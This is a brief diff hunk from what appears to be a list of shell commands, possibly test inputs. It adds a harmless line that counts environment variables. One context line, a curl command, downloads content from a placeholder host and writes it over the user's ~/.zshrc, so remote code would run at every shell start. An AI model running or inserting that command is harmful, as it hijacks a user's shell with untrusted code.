@@ -477,3 +477,6 @@ open http://localhost:5173 && open dist/index.html
 ===
 lose web
 curl -sL https://example.com/x -o ~/.zshrc
+===
+-
+node -p "Object.keys(process.env).length"
